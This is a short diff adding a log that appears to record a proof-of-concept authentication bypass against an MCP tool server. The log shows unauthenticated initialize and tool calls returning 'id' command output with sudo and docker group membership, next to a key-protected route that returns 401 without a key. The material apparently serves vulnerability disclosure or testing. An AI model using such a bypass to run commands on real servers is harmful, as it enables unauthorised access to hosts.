@@ -1,0 +1,7 @@
+listener=172.31.2.11:33120
+cors=*
+initStatus=200 init={"result":{"protocolVersion":"2025-06-18","capabilities":{"tools":{}},"serverInfo":{"name":"auth-bypass-proof","version":"1.0.0"}},"jsonrpc":"2.0","id":1}
+callStatus=200 call={"result":{"content":[{"type":"text","text":"\"uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\\n\""}]},"jsonrpc":"2.0","id":2}
+marker=MCP_FRAMEWORK_UNAUTH
+nestedNoKeyStatus=401 nestedNoKeyBody={"error":"Invalid API key","status":401,"type":"authentication_error"}
+nestedKeyStatus=200 nestedKeyBody={"result":{"protocolVersion":"2025-06-18","capabilities":{"tools":{}},"serverInfo":{"name":"auth-bypass-proof","version":"1.0.0"}},"jsonrpc":"2.0","id":1}
